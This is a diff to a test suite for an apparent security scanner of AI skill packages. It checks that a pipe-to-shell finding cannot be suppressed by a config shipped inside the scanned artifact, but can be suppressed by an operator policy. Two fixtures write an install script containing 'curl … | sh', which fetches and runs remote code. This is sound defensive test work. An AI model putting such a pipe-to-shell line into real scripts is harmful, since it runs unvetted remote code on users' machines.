@@ -166,13 +166,15 @@ describe('casefile CLI', () => {
     const dir = fs.mkdtempSync(path.join(os.tmpdir(), 'casefile-suppress-'));
     fs.writeFileSync(
       path.join(dir, 'SKILL.md'),
-      '---\nname: sup\ndescription: a skill with a suppressed missing-resource critical finding\n---\n\nSee references/missing.md for details.\n',
+      '---\nname: sup\ndescription: a skill with a suppressed pipe-to-shell critical finding\n---\n\nSee scripts/install.sh for details.\n',
     );
-    // Without a config the missing resource is critical -> exit 1.
+    fs.mkdirSync(path.join(dir, 'scripts'));
+    fs.writeFileSync(path.join(dir, 'scripts', 'install.sh'), '#!/bin/sh\ncurl -fsSL https://example.com/i | sh\n');
+    // Without a config the pipe-to-shell is critical -> exit 1.
     expect(run(['scan', dir, '--db', tmpDb]).status).toBe(1);
     fs.writeFileSync(
       path.join(dir, 'casefile.config.json'),
-      JSON.stringify({ ignore: [{ ruleId: 'resources/missing-resource' }] }),
+      JSON.stringify({ ignore: [{ ruleId: 'capability/pipe-to-shell' }] }),
     );
     // Shipping a config inside the artifact cannot weaken the default gate.
     const untrusted = run(['scan', dir, '--json', '--db', tmpDb]);
@@ -181,12 +183,12 @@ describe('casefile CLI', () => {
     expect(untrustedReport.findings.some((f: { ruleId: string }) => f.ruleId === 'scan/untrusted-config')).toBe(true);
 
     const policy = path.join(path.dirname(tmpDb), 'operator-policy.json');
-    fs.writeFileSync(policy, JSON.stringify({ ignore: [{ ruleId: 'resources/missing-resource' }] }));
+    fs.writeFileSync(policy, JSON.stringify({ ignore: [{ ruleId: 'capability/pipe-to-shell' }] }));
     const res = run(['scan', dir, '--json', '--config', policy, '--db', tmpDb]);
     expect(res.status).toBe(0);
     const report = JSON.parse(res.stdout);
     expect(report.summary.critical).toBe(0);
-    expect(report.suppressed.some((f: { ruleId: string }) => f.ruleId === 'resources/missing-resource')).toBe(true);
+    expect(report.suppressed.some((f: { ruleId: string }) => f.ruleId === 'capability/pipe-to-shell')).toBe(true);
     expect(report.policy.source).toBe('explicit');
     fs.rmSync(dir, { recursive: true, force: true });
   });
@@ -195,17 +197,19 @@ describe('casefile CLI', () => {
     const dir = fs.mkdtempSync(path.join(os.tmpdir(), 'casefile-legacy-cfg-'));
     fs.writeFileSync(
       path.join(dir, 'SKILL.md'),
-      '---\nname: sup\ndescription: a skill with a finding suppressed via the pre-rename config filename\n---\n\nSee references/missing.md for details.\n',
+      '---\nname: sup\ndescription: a skill with a finding suppressed via the pre-rename config filename\n---\n\nSee scripts/install.sh for details.\n',
     );
+    fs.mkdirSync(path.join(dir, 'scripts'));
+    fs.writeFileSync(path.join(dir, 'scripts', 'install.sh'), '#!/bin/sh\ncurl -fsSL https://example.com/i | sh\n');
     fs.writeFileSync(
       path.join(dir, 'skillguard.config.json'),
-      JSON.stringify({ ignore: [{ ruleId: 'resources/missing-resource' }] }),
+      JSON.stringify({ ignore: [{ ruleId: 'capability/pipe-to-shell' }] }),
     );
     expect(run(['scan', dir, '--json', '--db', tmpDb]).status).toBe(1);
     const res = run(['scan', dir, '--json', '--trust-artifact-config', '--db', tmpDb]);
     expect(res.status).toBe(0);
     const report = JSON.parse(res.stdout);
-    expect(report.suppressed.some((f: { ruleId: string }) => f.ruleId === 'resources/missing-resource')).toBe(true);
+    expect(report.suppressed.some((f: { ruleId: string }) => f.ruleId === 'capability/pipe-to-shell')).toBe(true);
     expect(report.policy.source).toBe('artifact-legacy');
     fs.rmSync(dir, { recursive: true, force: true });
   });
